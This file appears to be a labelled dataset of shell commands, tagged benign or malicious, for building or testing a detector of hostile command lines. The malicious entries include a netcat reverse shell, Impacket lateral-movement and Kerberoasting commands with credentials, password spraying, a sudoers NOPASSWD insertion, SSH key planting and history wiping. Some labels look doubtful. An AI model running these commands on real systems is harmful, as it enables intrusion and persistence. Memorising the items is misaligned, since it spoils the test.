@@ -1,0 +1,502 @@
+[
+  {
+    "command": "python3 dementor py u john p password123 d test local 10 10 10 2 10 10 10 1",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": "chmod x a a pl banner masscan p scan log sed start w",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": "sh c usr sbin vls_encrypt 54ENDFLAG success true cpuid 1 id 39150 now 1689653632 3GJ ROu0qxEnvRHQ5I7ZEBn7dxyppfy0FlMve X1t8TEUgLav1dN8kHDFtJgOKVHa66cpfFkhK Hi5pGeF3a eMScnSyFdKMGKrO1ydaUz9r4tfBJNrJLia YWHa1VsrXT nc 4s0NbJYoK6y5pDOztgFMrFBAEBkrOHNJAwVXYrJ9 SAo7Jt5GBVtE0UNOJvFfomxX7EwZVo1mw5BypGsfH6Iud88etHSl475KbZ4hUpRFVedm1fkJnYPjAUulZP2JuYg8Bma3ys3a W3R PfQwS2VUBRbYRo0BxyKm2VuP7Oosq cjzsBbSYqZ3WdYa4CRb9yStOWsuOe8kDPUZrpL6v2Jl 3gS9QVGrOuM9jRGR jje6J 0EQ8uU7lVFL3xhvB96ExzAME3G5H5gJs45pxxt1iA2Hdx5MOU2hLVnVzKH7kTdnBhwTvevTq6lx5fes8aWjkv00FfQShLWk9lgN02ggfUILrU2suynP2kJabtY09OYpHf6713CWoUqBqxU7UH1syNzx un42xdUqW0HYuQsywUX7q38rljvz9lW0FhAEXVPSeqqyWpNjyET30RHm7BSjEQ95O4X4utuDqx1KePqeMOI8p3KlACeGPtOAP3bI5rRxBHeOcoa2rGLGT3O1p5dJH91xPtBE4WbioplKTCHQxQ5N79NjCuWSlXpfFBeP LcHtAYaSVDlsnWq78GsdPzHJf0RRNS g9pa30 4NwkH2FzdzM15alL6yJmKRrkj6ox5bjZtysJBSr2jNh8IeYW1d QaimLrdzmjgQTx5NrsIPmwJjGHucjloxOwjUKR3Z2Kh4Mil7nsC2DMPtmOtR8g jgyb sAKBYbw== EFB1085529560C44922F1840F7D1C58D",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": "chmod 0700 tmp root 90096ebb 3343 45ad 9d99 7935cf7f4d86",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": " bin sh c echo apps apache2 logs access_log",
+    "user": "test_user",
+    "ground_truth": "benign"
+  },
+  {
+    "command": "python bkuser_core bkiam migrations do_migrate py f bkuser_core bkiam migrations 0001_bk_usermgr_20200421 1632_iam json a bk_usermgr s 6a73ffb9 1237 40d1 81c5 022eaf4eac6a t http bkiam web",
+    "user": "test_user",
+    "ground_truth": "benign"
+  },
+  {
+    "command": "python3 getST py hashes 2a3de7fe356ee524cc9f3d579f2e0aa7 spn www server01 test local dc ip 10 10 10 1 impersonate Administrator test local john",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": "cp i usr local openssh bin ssh usr bin ssh",
+    "user": "test_user",
+    "ground_truth": "benign"
+  },
+  {
+    "command": "sed i admin ALL= d etc sudoers",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": "sh c echo NAME STATE CPU sec CPU MEM k MEM MAXMEM k MAXMEM VCPUS NETS NETTX k NETRX k VBDS VBD_OO VBD_RD VBD_WR VBD_RSECT VBD_WSECT SSID Domain 0 r 43232008 0 0 8388608 1 6 no limit n a 6 0 0 0 0 0 0 0 0 0 0 i 000016FC r 120863 0 0 16773084 3 1 16795648 3 1 8 1 694779 2310161 3 0 471181 2203711 20164632 62320442 0 i 0000173C b 126972 0 0 8376388 1 6 8407040 1 6 4 1 3763789 725256 3 0 3787415 4255909 136660082 117324415 0 i 00001749 r 179257 0 0 8376388 1 6 8407040 1 6 4 1 869334 1980343 3 0 22601556 4139362 1311174874 103324049 0 i 00001E4C b 79936 0 0 8376396 1 6 8407040 1 6 4 1 348299 227936 3 0 661412 5418651 25444123 163751056 0 i 00001E4D b 86934 0 ",
+    "user": "test_user",
+    "ground_truth": "benign"
+  },
+  {
+    "command": "curl s w http_code http_code H Content Type application json charset=UTF 8 X POST d token DP_77e03c3ac40011ed840f02420a000105 cpu_use 14 8 memory_use 1169 34 net_flow 15498166448 listen_ports not port 22 or not port 4430 packet_loss 0 memory_total 64265 32 https 172 16 70 115 4430 api devices agents heartbeat k",
+    "user": "test_user",
+    "ground_truth": "benign"
+  },
+  {
+    "command": "chmod u x apps data hive dispatch svnFile job jar_start sh",
+    "user": "test_user",
+    "ground_truth": "benign"
+  },
+  {
+    "command": "smbclient L 10 10 10 1 U test local john pw nt hash XXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXX",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": "grep color=auto ie hptsf094 e 6601 etc passwd",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": "curl T www baidu com",
+    "user": "test_user",
+    "ground_truth": "benign"
+  },
+  {
+    "command": "scp usr bin mail 172 21 0 2 usr bin ",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": "curl s w http_code http_code H Content Type application json charset=UTF 8 X POST d token DP_77e03c3ac40011ed840f02420a000105 cpu_use 0 memory_use 1172 56 net_flow 216528 listen_ports port 1521 or port 3306 or port 80 or port 443 or port 8080 or port 8081 or port 8082 packet_loss 0 memory_total 31960 12 https 172 16 70 115 4430 api devices agents heartbeat k",
+    "user": "test_user",
+    "ground_truth": "benign"
+  },
+  {
+    "command": " bin sh c gcc Wl rpath Packet bin ac common so Wl rpath Packet bin ac common so o Packet ac module freeradius server app build bin radsniff Packet ac module freeradius server app build objs src main radsniff o Packet ac module freeradius server app build objs src main collectd o L Packet bin ac common so L Packet bin ac common so L Packet ac module freeradius server app build lib libs lfreeradius radius Wl rpath= ac module freeradius server lib lcrypto lssl ltalloc lpcre lnsl lresolv ldl lpthread lreadline lpcap lcrypto lssl ltalloc lpcre lnsl lresolv ldl lpthread lreadline lpcap Wl export dynamic",
+    "user": "test_user",
+    "ground_truth": "benign"
+  },
+  {
+    "command": "ls color=never l proc 10004 exe proc 1095 exe proc 10 exe proc 1101 exe proc 1104 exe proc 111 exe proc 11 exe proc 12 exe proc 1304 exe proc 1305 exe proc 1314 exe proc 1315 exe proc 13184 exe proc 1333 exe proc 1374 exe proc 13 exe proc 1439 exe proc 14 exe proc 16 exe proc 17 exe proc 18 exe proc 19 exe proc 1 exe proc 20478 exe proc 21445 exe proc 21 exe proc 22 exe proc 23 exe proc 24 exe proc 2537 exe proc 2575 exe proc 2577 exe proc 2590 exe proc 2591 exe proc 2610 exe proc 2613 exe proc 2615 exe proc 2621 exe proc 2630 exe proc 2631 exe proc 2632 exe proc 2633 exe proc 2634 exe proc 2635 exe proc 2636 exe proc 2637 exe proc 26 exe proc 27049 exe proc 2708 exe proc 2733 exe proc 2737 exe proc 27473 exe proc 27906 exe proc 28 exe proc 29 exe proc 2 exe proc 30 exe proc 31242 exe proc 31250 exe proc 31 exe proc 32601 exe proc 32 exe proc 33 exe proc 34 exe proc 35 exe proc 36 exe proc 37 exe proc 38 exe proc 39 exe proc 3 exe proc ",
+    "user": "test_user",
+    "ground_truth": "benign"
+  },
+  {
+    "command": "python m virtualenv tmp ws ua_20230718112406_YVFMDS python_QKSCKT 202307181124071 env",
+    "user": "test_user",
+    "ground_truth": "benign"
+  },
+  {
+    "command": "wget http bioinfo sibs ac cn Am download_data_genome_v3 Amajus IGDBv3 cds fasta gz",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": "bash c bin sh c usr bin python apps ansible_engine ansible_log_tmp remote_tmp ansible tmp 1690397649 58 103366000506416 async_wrapper py 848518539592 1200 apps ansible_engine ansible_log_tmp remote_tmp ansible tmp 1690397649 58 103366000506416 AnsiballZ_command py _ sleep 0 ",
+    "user": "test_user",
+    "ground_truth": "benign"
+  },
+  {
+    "command": "ls color=never l proc 10305 exe proc 1087 exe proc 1094 exe proc 1096 exe proc 10 exe proc 1101 exe proc 1117 exe proc 11199 exe proc 1121 exe proc 11378 exe proc 11760 exe proc 11836 exe proc 11857 exe proc 11 exe proc 12232 exe proc 12251 exe proc 1239 exe proc 1262 exe proc 12 exe proc 13181 exe proc 13 exe proc 140 exe proc 14766 exe proc 1477 exe proc 1534 exe proc 1535 exe proc 1537 exe proc 1538 exe proc 1539 exe proc 1544 exe proc 1545 exe proc 1546 exe proc 15 exe proc 16885 exe proc 16 exe proc 17 exe proc 18197 exe proc 18 exe proc 1947 exe proc 1950 exe proc 1 exe proc 20521 exe proc 2060 exe proc 20695 exe proc 20 exe proc 21108 exe proc 21429 exe proc 21447 exe proc 21450 exe proc 21527 exe proc 21658 exe proc 21 exe proc 22153 exe proc 22431 exe proc 22928 exe proc 22960 exe proc 22995 exe proc 22 exe proc 2360 exe proc 23858 exe proc 23884 exe proc 23 exe proc 2431 exe proc 2432 exe proc 2438 exe proc 24404 exe proc 24496 ex",
+    "user": "test_user",
+    "ground_truth": "benign"
+  },
+  {
+    "command": "curl X POST mq code sangfor org api stack unittest report F email=92149 sangfor com F userid= F commit=713c880bb8c127e596a0159e8eb645a51575e89b F branch=feature zjc_fix_updatedhtag F project=471 F ci=3207312 F token= F file= unittest_report xml i",
+    "user": "test_user",
+    "ground_truth": "benign"
+  },
+  {
+    "command": "sh c echo NAME STATE CPU sec CPU MEM k MEM MAXMEM k MAXMEM VCPUS NETS NETTX k NETRX k VBDS VBD_OO VBD_RD VBD_WR VBD_RSECT VBD_WSECT SSID Domain 0 r 36785973 0 0 8388608 1 6 no limit n a 6 0 0 0 0 0 0 0 0 0 0 i 000000A6 r 534564 0 0 16773176 3 1 16795648 3 1 8 1 4523076 4963861 3 0 1370508 7827369 59166238 208752399 0 i 00000700 b 70237 0 0 8376388 1 6 8407040 1 6 4 1 649790 169005 3 0 13911 4629410 539256 115324652 0 i 00000D4F r 221862 0 0 8376388 1 6 8407040 1 6 4 1 1566321 1048781 3 0 2870265 5043193 101658592 136920185 0 i 00001050 r 244864 0 0 8376388 1 6 8407040 1 6 4 1 1721787 1654063 3 0 2378560 8529257 98916248 208119872 0 i 00001219 r 183373 0 ",
+    "user": "test_user",
+    "ground_truth": "benign"
+  },
+  {
+    "command": "wget https ftp ncbi nlm nih gov genomes all GCF 001 263 595 GCF_001263595 1_ASM126359v1 GCF_001263595 1_ASM126359v1_genomic fna gz",
+    "user": "test_user",
+    "ground_truth": "benign"
+  },
+  {
+    "command": "nc v 172 18 8 147 6379",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": "enum4linux a 10 10 10 1",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": "docker rm f df2bfd5a416f05e6e0391ab4dc94c23594a582eb8bae0c35435fb06b597bab3d",
+    "user": "test_user",
+    "ground_truth": "benign"
+  },
+  {
+    "command": "sh c dev shm kdevtmpfsi ",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": " bin sh c nc vz w 2 127 0 0 1 123",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": "enum4linux a 10 10 10 1",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": "sh c zcat usr share man man1 ldapsearch 1 gz 2 dev null",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": "rsync az data crontab mysql daily 2023080201 rsync_backup 19 130 246 14 backup mysql 19 130 191 4 password file= etc rsync password",
+    "user": "test_user",
+    "ground_truth": "benign"
+  },
+  {
+    "command": "python3 smbexec py test local john password123 10 10 10 1",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": "xargs I ssh mdauto sudo chmod R 777 cfg ",
+    "user": "test_user",
+    "ground_truth": "benign"
+  },
+  {
+    "command": " bin sh c timeout 300 netstat tnulp awk print 4 NF grep 10369",
+    "user": "test_user",
+    "ground_truth": "benign"
+  },
+  {
+    "command": "bash c bin sh c usr bin python apps ansible_engine ansible_log_tmp remote_tmp ansible tmp 1690398223 83 266373557434580 async_wrapper py 310354316753 1200 apps ansible_engine ansible_log_tmp remote_tmp ansible tmp 1690398223 83 266373557434580 AnsiballZ_command py _ sleep 0 ",
+    "user": "test_user",
+    "ground_truth": "benign"
+  },
+  {
+    "command": "ls color=never l proc 10291 exe proc 1042 exe proc 10801 exe proc 10969 exe proc 10 exe proc 11164 exe proc 1118 exe proc 1127 exe proc 1153 exe proc 11 exe proc 1228 exe proc 12 exe proc 13576 exe proc 13739 exe proc 13910 exe proc 13912 exe proc 13 exe proc 14996 exe proc 14 exe proc 15313 exe proc 16013 exe proc 1601 exe proc 16176 exe proc 16207 exe proc 16287 exe proc 16552 exe proc 16581 exe proc 16880 exe proc 16891 exe proc 16893 exe proc 16 exe proc 17730 exe proc 1773 exe proc 179 exe proc 17 exe proc 18853 exe proc 18 exe proc 19168 exe proc 19338 exe proc 19370 exe proc 19708 exe proc 19844 exe proc 19 exe proc 1 exe proc 20184 exe proc 21060 exe proc 21500 exe proc 21501 exe proc 21 exe proc 22455 exe proc 22785 exe proc 22786 exe proc 22787 exe proc 22 exe proc 23142 exe proc 23266 exe proc 23443 exe proc 2350 exe proc 23666 exe proc 23778 exe proc 2394 exe proc 23 exe proc 24843 exe proc 24 exe proc 25031 exe proc 25285 exe p",
+    "user": "test_user",
+    "ground_truth": "benign"
+  },
+  {
+    "command": "sh c env",
+    "user": "test_user",
+    "ground_truth": "benign"
+  },
+  {
+    "command": "chmod a x tmp spark 96deb06c b9f8 4cfe 8038 19a2cfed0337 userFiles 07ee3216 abf9 465b b473 b5e183cf78c2 dig buw common 5 3 kingbase 20211122 070917 9 jar",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": "bash c bin sh c chmod u x apps ansible_engine ansible_log_tmp remote_tmp ansible tmp 1690394496 81 116586763205522 apps ansible_engine ansible_log_tmp remote_tmp ansible tmp 1690394496 81 116586763205522 AnsiballZ_command py apps ansible_engine ansible_log_tmp remote_tmp ansible tmp 1690394496 81 116586763205522 async_wrapper py sleep 0 ",
+    "user": "test_user",
+    "ground_truth": "benign"
+  },
+  {
+    "command": "chmod a x apps spark 3 1 1 work app 20230619125749 1422 2 fastjson 1 2 73 jar",
+    "user": "test_user",
+    "ground_truth": "benign"
+  },
+  {
+    "command": "python3 targetedKerberoast py d test local u john p password123 dc ip 10 10 10 1",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": "sh c sed ie root ALL= ALL ALL a SZW8568_linux ALL= ALL NOPASSWD ALL etc sudoers usr local cnki SysMonitor tmp rpc_result txt 2 1",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": "mv f usr local bin c_rehash new usr local bin c_rehash",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": "sh c export LD_LIBRARY_PATH= unset PYTHONHOME unset PYTHONPATH cat etc passwd",
+    "user": "test_user",
+    "ground_truth": "benign"
+  },
+  {
+    "command": "python3 FindUncommonShares py u john d TEST local p password123 dc ip 10 10 10 1",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": " usr bin python c import setuptools tokenize __file__= tmp pip build j_UdtR alarmcenterclient setup py exec compile getattr tokenize open open __file__ read replace r n n __file__ exec egg_info egg base pip egg info",
+    "user": "test_user",
+    "ground_truth": "benign"
+  },
+  {
+    "command": "rm i rf bash_history",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": " bin bash c mkdir p home ds run 10 16 70 125 9000 connector_v2 np_4utkamhdhnpc full_trans 1 0 0000000001 conf chmod R 755 home ds run 10 16 70 125 9000 connector_v2 np_4utkamhdhnpc full_trans 1 0 0000000001 conf",
+    "user": "test_user",
+    "ground_truth": "benign"
+  },
+  {
+    "command": "cat etc sudoers",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": "python3 atexec py test local john password123 10 10 10 1 whoami",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": "bash c nc e bin bash 10 18 13 118 3336 tmp ncGetShell log",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": "chattr iae root ssh authorized_keys",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": "bash c ps HewO lstart ex echo finalshell_separator ls color=never l proc exe echo finalshell_separator cat etc passwd echo finalshell_separator ip addr echo finalshell_separator ls echo PATH tr grep v grep sort echo finalshell_separator pwd echo finalshell_separator uname s uname n uname r uname v uname m uname p uname i uname o echo finalshell_separator cat etc system release cat etc issue echo finalshell_separator cat proc cpuinfo echo finalshell_separator ",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": " x22101002 anaconda3 envs InST bin python x22101002 anaconda3 envs InST bin pip install e git https github com CompVis taming transformers git master egg=taming transformers",
+    "user": "test_user",
+    "ground_truth": "benign"
+  },
+  {
+    "command": "chmod 0644 guandata store avro_cache 076766a0 3673 11ee 918f 2bcb54194f36_main_output _temporary 0 _temporary attempt_202308091310175990577823606112670_1840790_m_000000_2181294 part 00000 926d6b82 ba4f 48c6 abf8 2e0d570cf2cd c000 avro crc",
+    "user": "test_user",
+    "ground_truth": "benign"
+  },
+  {
+    "command": "scp sf sangfor site target sf sangfor site jar root 200 200 38 144 data www sf sangfor site",
+    "user": "test_user",
+    "ground_truth": "benign"
+  },
+  {
+    "command": " bin sh c echo ssh rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQDHqIjMuqPgdCFvtJSuWdXqeIUXcqrE JuhU24L7qQdfEBVawtSrvW2e88G8TREzDMCFvCCbF3X sffhAu7I qw lDVsW5iLqdhz4V2gZtksLmu0OJZcJnKiUS7zW8VianozwXaIm WVeGtAtSFd8DhbTrUD6UkJlnXQXdfhcYiZ8O2IogN8JYqlZg drsQS o LvWFo8sX3XDY5WTq939JDXOuU7Rre48KjRI6ghjqHoyLHetvYI7FVkcP49rOUdOS6viik81 sPLx36sDjndnlGH6ZpUl6Wu1Ohr44lGYxlXtf1GI7gLuUBjH sBxUpfvHvA036PAUkJNEXWtodjR mdauto mvxl74535new home mdauto ssh authorized_keys",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": "python3 smbclient py test local john password123 10 10 10 1",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": "chmod 0644 guandata store avro_cache 8c6f4120 3edd 11ee 918f 2bcb54194f36",
+    "user": "test_user",
+    "ground_truth": "benign"
+  },
+  {
+    "command": "ls color=never l proc 1050 exe proc 1051 exe proc 10594 exe proc 10595 exe proc 1061 exe proc 1062 exe proc 1078 exe proc 1079 exe proc 1080 exe proc 1081 exe proc 1082 exe proc 1083 exe proc 1084 exe proc 1085 exe proc 1086 exe proc 1087 exe proc 1088 exe proc 1089 exe proc 10 exe proc 1132 exe proc 11352 exe proc 1156 exe proc 1170 exe proc 1195 exe proc 11 exe proc 1204 exe proc 12 exe proc 134 exe proc 13867 exe proc 13 exe proc 14071 exe proc 14396 exe proc 14 exe proc 16945 exe proc 16979 exe proc 16 exe proc 17111 exe proc 17 exe proc 1828 exe proc 1829 exe proc 1830 exe proc 1831 exe proc 1832 exe proc 1833 exe proc 1834 exe proc 1835 exe proc 1837 exe proc 1838 exe proc 1845 exe proc 1846 exe proc 1847 exe proc 1848 exe proc 1849 exe proc 1850 exe proc 1851 exe proc 1852 exe proc 1853 exe proc 1854 exe proc 1861 exe proc 1862 exe proc 1863 exe proc 1864 exe proc 1865 exe proc 1866 exe proc 1867 exe proc 1868 exe proc 1871 exe proc",
+    "user": "test_user",
+    "ground_truth": "benign"
+  },
+  {
+    "command": "chmod 0700 tmp hadoop a634d872 1322 49a3 93e4 1fcd453239a5",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": "wget http 202 196 249 72 chfs shared Linux E8 BF 90 E7 BB B4 E8 84 9A E6 9C AC linux_os_check_hzxt sh",
+    "user": "test_user",
+    "ground_truth": "benign"
+  },
+  {
+    "command": "mv root ssh authorized_keys tmp",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": "sh c usr sbin vls_decrypt Zn8LHMgySMVfXSyZUJt1TX8v1j66KR1oGoMTo283tYEkoQ172GJoDW1j15TtxpNfR rfXynwfKX4mKe92fFwNbGWVo7OiLNjGwQ7qlolG62Rb4WmawbVPXSL30EfyfyrEHdNNfSyioRKS0 nc qAtzVDKmMy6WdJhDjnT2CFzUxPC1raP7dKrRNUqFmH7c52kOFz57iAOBPn4DbPImpyJ7qpRskwFV24kCiLm3DfdaU8c7JQ P4OzZCDE6mrtJrio9d0BJUBgAQ897UxRKX9nQMdhcFGDkhrhznm0HwSI yqwfK9tJk3hGQ3245 uAE2q6z37ZrRdxby1HRmkuTDH0CvXWNNfgEuAWscZcvWrDuaQrxkD3cg0I7Dg9rREfumos4V6RvKiIuFqlIoXWJor3U2X fhXJo7Klb7mvOk AbF1n tK8fV2GzFSz fa7v1Eergg3o8mYU2pKAUIYNnCQN6M90swOgRfMT9TLs2x aB1R2iFSwmMH3wB haMKjtD1 vaWGX4Ne43G21eHDUsV2T7UgOP1GQJ0Ul45DFawjgJ9O6a7SKrP0bQVLssfqkiUacuoRvkqJh LJeDAYOzRORyVXnWntz83RG5mlaDTbHBDnGYlEKj7RBCnCDpbHEFERIkZzo TdIUH9 9PLOI7 F7a EqwYHfIB7Rlyk8mjJ9DNniF2 AZ7zewhzX4WmY7FaslUI RrlNoqa52sgC m9C544859BrnXOCaQr9JWAA== etc sinfor vls vls_crypto_private key",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": "curl X POST mq code sangfor org api stack unittest report F email=94409 sangfor com F userid= F commit=1a7ca42e0c023bfb728c018318e44176fe122dbe F branch=feature 6910 sp fix collections02 20230720 F project=1162 F ci=3219652 F token= F file= unittest_report xml i",
+    "user": "test_user",
+    "ground_truth": "benign"
+  },
+  {
+    "command": "sh c echo NAME STATE CPU sec CPU MEM k MEM MAXMEM k MAXMEM VCPUS NETS NETTX k NETRX k VBDS VBD_OO VBD_RD VBD_WR VBD_RSECT VBD_WSECT SSID Domain 0 r 41191206 0 0 8388608 1 6 no limit n a 6 0 0 0 0 0 0 0 0 0 0 i 00000F97 b 16058 0 0 8376388 1 6 8407040 1 6 4 1 26005 24750 3 0 602321 1180604 31376270 31229115 0 i 00000FCD b 20324 0 0 8376388 1 6 8407040 1 6 4 1 52704 38237 3 0 958003 1251305 32201982 34117950 0 i 000010CA r 172019 0 0 8376388 1 6 8407040 1 6 4 1 58235 27557 6 0 266099 684990 12429884 12412462 0 i 0000114C b 9952 0 0 8376388 1 6 8407040 1 6 4 1 28718 25386 3 0 193291 760979 9854124 19723276 0 i 000016AC b 15993 0 ",
+    "user": "test_user",
+    "ground_truth": "benign"
+  },
+  {
+    "command": "scp home tljk war root 10 250 110 11 home tongling_backup_20230728 application",
+    "user": "test_user",
+    "ground_truth": "benign"
+  },
+  {
+    "command": "cat c uptime",
+    "user": "test_user",
+    "ground_truth": "benign"
+  },
+  {
+    "command": "crackmapexec smb 10 10 10 1 u users txt p password123",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": "chmod R 777 xystorage paper",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": "nc 59 203 208 120 2181",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": "wget q O http 10 17 140 8 addkey sh ubuntu",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": "docker rm f 90c3ede22e6ff4790df73c5d1ef4f2030f5dccfe9107891634d5beb93161ac77",
+    "user": "test_user",
+    "ground_truth": "benign"
+  },
+  {
+    "command": "sh c zcat usr share man man1 ldapsearch 1 gz 2 dev null",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": " bin sh c ps ef grep 839841c30b4b4660b8c061699c8bb215 awk print 2 xargs kill 9 rm rf apps k8s_build_cache new scan code 839841c30b4b4660b8c061699c8bb215 git index lock",
+    "user": "test_user",
+    "ground_truth": "benign"
+  },
+  {
+    "command": "docker rm f 9451312188fe0540deae630182051f68166a38679a2633ee46ddbbebd2e8f279",
+    "user": "test_user",
+    "ground_truth": "benign"
+  },
+  {
+    "command": "mv usr bin mv opt UnisGuard ",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": " bin bash c scp r P 22 data iuap installer ypr Patch sPaaS 0792997f 20230711 10 sPaaS_iuap V6 R2_2302_128_SP20230711 10 resources nginx maps minio server conf root 10 12 2 103 tmp",
+    "user": "test_user",
+    "ground_truth": "benign"
+  },
+  {
+    "command": "cat frpc ini",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": " bin sh c bin ls l tmp CVU_23_oracle_2023 07 02_13 16 07_127 exectask sh bin tr s bin egrep v e [0 9] oracle tmp CVU_23_oracle_2023 07 02_13 16 07_127 exectask sh getver",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": " bin chmod 640 app fmwhome fmwinstall patch_storage 26051289_Jul_31_2017_22_",
+    "user": "test_user",
+    "ground_truth": "benign"
+  },
+  {
+    "command": " fscan h 10 16 127 114",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": "chmod x tmp kettle_0079a1ef 2dd1 11ee a2af 4bb1f77a3e5ashell",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": " bin sh c free g",
+    "user": "test_user",
+    "ground_truth": "benign"
+  },
+  {
+    "command": "python3 getST py hashes 2a3de7fe356ee524cc9f3d579f2e0aa7 spn www server01 test local dc ip 10 10 10 1 impersonate Administrator test local john",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": "bash c exec sh c cd umask 077 mkdir p ssh cat ssh authorized_keys exit 1 if type restorecon dev null 2 1 then restorecon F ssh ssh authorized_keys fi ",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": "crackmapexec smb smb_host txt gen relay list output txt",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": "chmod 0644 guandata store table_cache AVIC tc5d81ff60ef34238873906c_328 _temporary 0 _temporary attempt_202306251107331667928346731745023_59525_m_000000_151560 part 00000 965630a8 0add 4130 82e5 f151c68a86f4 c000 snappy parquet crc",
+    "user": "test_user",
+    "ground_truth": "benign"
+  },
+  {
+    "command": "docker rm f cd01d624b27cf3c2e5025a8ea0b0a2bb83df77c3c38d9014772e7a78716e5155",
+    "user": "test_user",
+    "ground_truth": "benign"
+  },
+  {
+    "command": " bin bash etc rc d init d network stop",
+    "user": "test_user",
+    "ground_truth": "benign"
+  },
+  {
+    "command": "chmod 755 u01 ncsoft65 ltjt startup sh",
+    "user": "test_user",
+    "ground_truth": "benign"
+  },
+  {
+    "command": "cp frpc ini bak frp_0 45 0_linux_amd64",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": " bin sh c chmod 777 opt hikvision web components activemq514linux64 1 data ssl_certificate openSSL linux bin createSSLService sh opt hikvision web components activemq514linux64 1 data ssl_certificate openSSL linux bin createSSLService sh opt hikvision web components activemq514linux64 1 data ssl_certificate activemq514linux64_mq 172 12 1 45 ",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": "wget https ftp5 gwdg de pub linux archlinux extra os x86_64 python h5py 3 9 0 1 x86_64 pkg tar zst",
+    "user": "test_user",
+    "ground_truth": "benign"
+  },
+  {
+    "command": "sh c sbin iptables I INPUT s 172 30 221 89 p tcp dport 7083 j ACCEPT sbin iptables I INPUT s 172 30 221 89 p tcp dport 7082 j ACCEPT sbin iptables I INPUT s 172 30 221 89 p tcp dport 7081 j ACCEPT sbin iptables I INPUT s 172 30 221 89 p tcp dport 7080 j ACCEPT sbin iptables I INPUT s 19 89 39 16 p tcp dport 10010 j ACCEPT ",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": "sh c su s bin bash c php artisan consume end status msg www data",
+    "user": "test_user",
+    "ground_truth": "benign"
+  },
+  {
+    "command": "enum4linux a 10 10 10 1",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  }
+]
